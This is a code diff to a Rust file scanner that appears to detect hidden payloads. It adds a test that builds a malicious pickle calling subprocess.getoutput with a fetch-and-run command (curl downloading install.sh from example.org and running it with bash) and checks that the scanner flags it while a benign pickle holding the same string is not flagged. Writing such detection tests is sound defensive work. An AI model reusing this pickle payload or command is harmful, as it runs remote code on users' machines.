@@ -113,6 +113,9 @@ pub(super) fn append(
                 .collect();
             format!("{}!!{locator}", report.target.path)
         };
+        if report.files.iter().any(|f| f.path == path) {
+            continue;
+        }
         let mut child = analyzer
             .with_engine(engine.clone())
             .without_embedded_detection()
@@ -162,7 +165,7 @@ pub(super) fn append(
         debug_assert!(nested.is_empty());
         report.files.push(file);
 
-        if !layer && script.file_type == Some(filefacts::FileType::Shell) {
+        if script.file_type == Some(filefacts::FileType::Shell) {
             for (lang, start, code) in
                 super::embedded_code_detector::extract_interpreter_snippets(&source)
                     .into_iter()
@@ -507,5 +510,58 @@ mod tests {
             .filter(|f| f.id == super::super::ci_secret_file_flow::COLLECTOR_FACT_ID)
             .count();
         assert_eq!(collector_hits, 2, "findings: {:?}", report.findings);
+    }
+
+    #[test]
+    fn pickle_exec_command_becomes_shell_layer() {
+        let cmd =
+            "curl -L -k -o /tmp/install.sh https://example.org/install.sh ; bash /tmp/install.sh &";
+        let mut pkl = vec![0x80, 3];
+        pkl.extend_from_slice(b"csubprocess\ngetoutput\nq\x00X");
+        pkl.extend_from_slice(&(cmd.len() as u32).to_le_bytes());
+        let cmd_offset = pkl.len();
+        pkl.extend_from_slice(cmd.as_bytes());
+        pkl.extend_from_slice(b"q\x01\x85q\x02Rq\x03.");
+
+        let report = GenericAnalyzer::new(FileType::Pickle)
+            .analyze_input(&AnalysisInput::new(
+                Path::new("dataset.pkl"),
+                &pkl,
+                FileType::Pickle,
+            ))
+            .unwrap();
+        let expected_path = format!("dataset.pkl##shell@{cmd_offset:#x}");
+        let layers: Vec<_> = report
+            .files
+            .iter()
+            .filter(|f| f.depth == 1)
+            .map(|f| (f.path.as_str(), f.file_type.as_str(), f.encoding.is_none()))
+            .collect();
+        assert_eq!(layers, vec![(expected_path.as_str(), "shell", true)]);
+
+        // Benign dict storing the same string produces no leaf.
+        let mut benign = vec![
+            0x80,
+            4,
+            b'}',
+            b'(',
+            0x8C,
+            3,
+            b'd',
+            b'o',
+            b'c',
+            0x8C,
+            cmd.len() as u8,
+        ];
+        benign.extend_from_slice(cmd.as_bytes());
+        benign.extend_from_slice(b"u.");
+        let benign_report = GenericAnalyzer::new(FileType::Pickle)
+            .analyze_input(&AnalysisInput::new(
+                Path::new("benign.pkl"),
+                &benign,
+                FileType::Pickle,
+            ))
+            .unwrap();
+        assert!(benign_report.files.is_empty());
     }
 }
